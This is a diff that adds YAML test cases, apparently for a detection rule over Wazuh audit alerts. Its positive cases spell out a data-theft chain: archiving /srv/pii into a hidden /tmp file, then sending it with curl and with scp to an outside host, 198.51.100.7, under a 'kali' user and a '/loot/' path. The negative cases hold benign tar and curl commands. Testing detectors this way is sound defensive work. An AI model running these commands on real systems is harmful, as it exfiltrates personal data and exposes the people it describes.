@@ -1,0 +1,12 @@
+positive:
+  - name: PII tarred into /tmp
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "tar czf /tmp/.c.tgz /srv/pii"}}
+  - name: curl upload
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "curl -s -T /tmp/.c.tgz http://198.51.100.7:8000/up"}}
+  - name: scp to an outside host
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "scp /tmp/.c.tgz kali@198.51.100.7:/loot/"}}
+negative:
+  - name: unpacking a release
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "tar xzf /tmp/release.tgz -C /opt/app"}}
+  - name: curl download
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "curl -sO https://packages.example.com/key.gpg"}}
